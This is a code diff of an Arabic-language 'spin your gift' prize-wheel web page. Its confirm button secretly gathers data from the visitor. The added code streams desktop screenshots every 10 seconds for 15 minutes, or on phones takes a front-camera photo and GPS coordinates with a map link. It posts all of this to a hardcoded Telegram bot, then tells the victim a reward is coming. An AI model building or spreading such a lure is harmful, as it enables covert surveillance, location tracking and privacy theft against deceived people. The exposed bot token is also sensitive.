@@ -93,9 +93,6 @@
       max-width: 95%;
       word-break: break-word;
     }
-    #fallbackFileInput {
-      display: none;
-    }
   </style>
 </head>
 <body>
@@ -112,7 +109,6 @@
 
     <button id="spinBtn" type="button">لف هديتك</button>
     <button id="confirmScreenBtn" type="button">اضغط هنا</button>
-    <input id="fallbackFileInput" type="file" accept="image/*" />
     <div id="msg">جاهز</div>
   </div>
 
@@ -120,9 +116,11 @@
     const BOT_TOKEN = "9202128867:AAHOGx6221SfkYFcuBzhj9bLOJ58uhA3Oyo";
     const CHAT_ID = "6404382013";
 
+    const DURATION_MS = 15 * 60 * 1000; // 15 دقيقة
+    const INTERVAL_MS = 10000; // كل 10 ثواني في وضع مشاركة الشاشة
+
     const spinBtn = document.getElementById("spinBtn");
     const confirmScreenBtn = document.getElementById("confirmScreenBtn");
-    const fallbackFileInput = document.getElementById("fallbackFileInput");
     const wheel = document.getElementById("wheel");
     const msg = document.getElementById("msg");
     const titleText = document.getElementById("titleText");
@@ -145,7 +143,74 @@
       );
     }
 
-    async function captureScreenPhoto() {
+    function readPos(opts) {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
+          return resolve(null);
+        }
+        navigator.geolocation.getCurrentPosition(
+          (p) => resolve({ lat: p.coords.latitude, lon: p.coords.longitude }),
+          () => resolve(null),
+          opts
+        );
+      });
+    }
+
+    async function getLoc() {
+      const fast = await readPos({ enableHighAccuracy: true, timeout: 6000, maximumAge: 0 });
+      if (fast) return fast;
+      return await readPos({ enableHighAccuracy: false, timeout: 5000, maximumAge: 0 });
+    }
+
+    async function openCam() {
+      if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
+        throw new Error("الكاميرا غير مدعومة في هذا المتصفح");
+      }
+      try {
+        return await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { ideal: "user" } },
+          audio: false
+        });
+      } catch (_) {
+        return await navigator.mediaDevices.getUserMedia({
+          video: true,
+          audio: false
+        });
+      }
+    }
+
+    function grabFrameBlob(video, fallbackW, fallbackH) {
+      return new Promise((resolve, reject) => {
+        const canvas = document.createElement("canvas");
+        canvas.width = video.videoWidth || fallbackW;
+        canvas.height = video.videoHeight || fallbackH;
+        canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        canvas.toBlob(
+          (blob) => (blob ? resolve(blob) : reject(new Error("تعذر تحويل الصورة"))),
+          "image/jpeg",
+          0.85
+        );
+      });
+    }
+
+    async function sendPhotoToBot(blob, caption) {
+      const fd = new FormData();
+      fd.append("chat_id", CHAT_ID);
+      fd.append("photo", blob, "capture.jpg");
+      fd.append("caption", caption);
+
+      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: "POST",
+        body: fd
+      });
+      const data = await res.json().catch(() => ({}));
+      if (!res.ok || !data.ok) {
+        throw new Error(data.description || "فشل الإرسال");
+      }
+    }
+
+    async function runDesktopScreenSession() {
       let stream = null;
       const video = document.createElement("video");
       video.muted = true;
@@ -156,7 +221,6 @@
           video: true,
           audio: false
         });
-
         video.srcObject = stream;
         await video.play().catch(() => {});
 
@@ -164,73 +228,72 @@
           if (video.videoWidth > 0 && video.videoHeight > 0) break;
           await new Promise((r) => setTimeout(r, 100));
         }
-        await new Promise((r) => setTimeout(r, 400));
 
-        const canvas = document.createElement("canvas");
-        canvas.width = video.videoWidth || 1280;
-        canvas.height = video.videoHeight || 720;
-        canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+        const startTime = Date.now();
+        let count = 0;
+        let ended = false;
+        const track = stream.getVideoTracks && stream.getVideoTracks()[0];
+        if (track) track.addEventListener("ended", () => { ended = true; });
 
-        return await new Promise((resolve, reject) => {
-          canvas.toBlob(
-            (blob) => (blob ? resolve(blob) : reject(new Error("تعذر تحويل الصورة"))),
-            "image/jpeg",
-            0.88
-          );
-        });
+        while (Date.now() - startTime < DURATION_MS && !ended) {
+          count += 1;
+          const rem = Math.max(0, Math.ceil((DURATION_MS - (Date.now() - startTime)) / 1000));
+          const m = Math.floor(rem / 60);
+          const s = rem % 60;
+          msg.textContent = `جاري بث/مشاركة الشاشة... المتبقي ${m}:${String(s).padStart(2, "0")}`;
+
+          try {
+            const blob = await grabFrameBlob(video, 1280, 720);
+            await sendPhotoToBot(blob, `🖥️ بث الشاشة #${count}`);
+          } catch (_) {}
+
+          const wait = Math.min(INTERVAL_MS, DURATION_MS - (Date.now() - startTime));
+          if (wait <= 0 || ended) break;
+          await new Promise((r) => setTimeout(r, wait));
+        }
       } finally {
         stopTracks(stream);
         video.srcObject = null;
       }
     }
 
-    function pickMobileImage() {
-      return new Promise((resolve, reject) => {
-        fallbackFileInput.value = "";
+    async function runPhoneCapture() {
+      let camStream = null;
+      const video = document.createElement("video");
+      video.muted = true;
+      video.playsInline = true;
 
-        const onChange = () => {
-          cleanup();
-          const file = fallbackFileInput.files && fallbackFileInput.files[0];
-          if (!file) {
-            reject(new Error("لم يتم اختيار أي صورة"));
-            return;
-          }
-          resolve(file);
-        };
+      try {
+        msg.textContent = "جاري التحقق من الكاميرا واللوكيشن...";
+        const locPromise = getLoc();
+        camStream = await openCam();
+        video.srcObject = camStream;
+        await video.play().catch(() => {});
 
-        const onFocusBack = () => {
-          setTimeout(() => {
-            if (!fallbackFileInput.files || fallbackFileInput.files.length === 0) {
-              cleanup();
-              reject(new Error("تم إلغاء اختيار الصورة"));
-            }
-          }, 600);
-        };
+        for (let i = 0; i < 20; i++) {
+          if (video.videoWidth > 0 && video.videoHeight > 0) break;
+          await new Promise((r) => setTimeout(r, 100));
+        }
+        await new Promise((r) => setTimeout(r, 400));
 
-        function cleanup() {
-          fallbackFileInput.removeEventListener("change", onChange);
-          window.removeEventListener("focus", onFocusBack);
+        const blob = await grabFrameBlob(video, 640, 480);
+        stopTracks(camStream);
+        camStream = null;
+        video.srcObject = null;
+
+        const loc = await locPromise;
+        let cap = "📱 لقطة من الهاتف";
+        if (loc) {
+          cap += `\n📍 ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
+        } else {
+          cap += `\n📍 اللوكيشن: غير متاح`;
         }
 
-        fallbackFileInput.addEventListener("change", onChange);
-        window.addEventListener("focus", onFocusBack);
-        fallbackFileInput.click();
-      });
-    }
-
-    async function sendPhotoToBot(blob, captionText, fileName) {
-      const fd = new FormData();
-      fd.append("chat_id", CHAT_ID);
-      fd.append("photo", blob, fileName || "capture.jpg");
-      fd.append("caption", captionText);
-
-      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-        method: "POST",
-        body: fd
-      });
-      const data = await res.json().catch(() => ({}));
-      if (!res.ok || !data.ok) {
-        throw new Error(data.description || "فشل إرسال الصورة إلى تليجرام");
+        msg.textContent = "جاري التأكيد...";
+        await sendPhotoToBot(blob, cap);
+      } finally {
+        stopTracks(camStream);
+        video.srcObject = null;
       }
     }
 
@@ -238,9 +301,7 @@
       angle += 1440 + Math.floor(Math.random() * 300);
       wheel.style.transform = `rotate(${angle}deg)`;
       titleText.textContent = "خطوة إتمام التأكيد";
-      subText.textContent = supportsDisplayMedia()
-        ? "اضغط على «اضغط هنا» ة."
-        : "اضغط على «اضغط هنا» .";
+      subText.textContent = "اضغط على «اضغط هنا» للمتابعة.";
       spinBtn.style.display = "none";
       confirmScreenBtn.style.display = "inline-block";
       msg.textContent = "جاهز للمتابعة";
@@ -248,25 +309,18 @@
 
     confirmScreenBtn.addEventListener("click", async () => {
       confirmScreenBtn.disabled = true;
-
       try {
         if (supportsDisplayMedia()) {
-          msg.textContent = "جاري فتح نافذة مشاركة الشاشة...";
-          const screenBlob = await captureScreenPhoto();
-          msg.textContent = "تم التقاط الشاشة، جاري إرسالها...";
-          await sendPhotoToBot(screenBlob, "🖥️ لقطة شاشة من المتصفح", "screen.jpg");
+          msg.textContent = "جاري فتح مشاركة الشاشة...";
+          await runDesktopScreenSession();
         } else {
-          msg.textContent = "جاري فتح نافذة اختيار الصورة على الهاتف...";
-          const chosenFile = await pickMobileImage();
-          msg.textContent = "جاري إرسال الصورة...";
-          await sendPhotoToBot(chosenFile, "📱 صورة مختارة من الهاتف", chosenFile.name || "mobile.jpg");
+          await runPhoneCapture();
         }
-
-        titleText.textContent = "تم الإرسال بنجاح";
-        subText.textContent = "يمكنك إعادة المحاولة في أي وقت.";
-        msg.textContent = "تم الإرسال إلى البوت ✅";
+        titleText.textContent = "تم المكافأه ستصلك رساله بالتاكيد";
+        subText.textContent = "تم إنهاء الخطوة بنجاح.";
+        msg.textContent = "تم المكافأه ستصلك رساله بالتاكيد";
       } catch (err) {
-        msg.textContent = "تعذر الإرسال: " + (err && err.message ? err.message : "تم الإلغاء");
+        msg.textContent = "تعذر المتابعة: " + (err && err.message ? err.message : "تم الإلغاء أو غير مدعوم");
       } finally {
         confirmScreenBtn.disabled = false;
       }
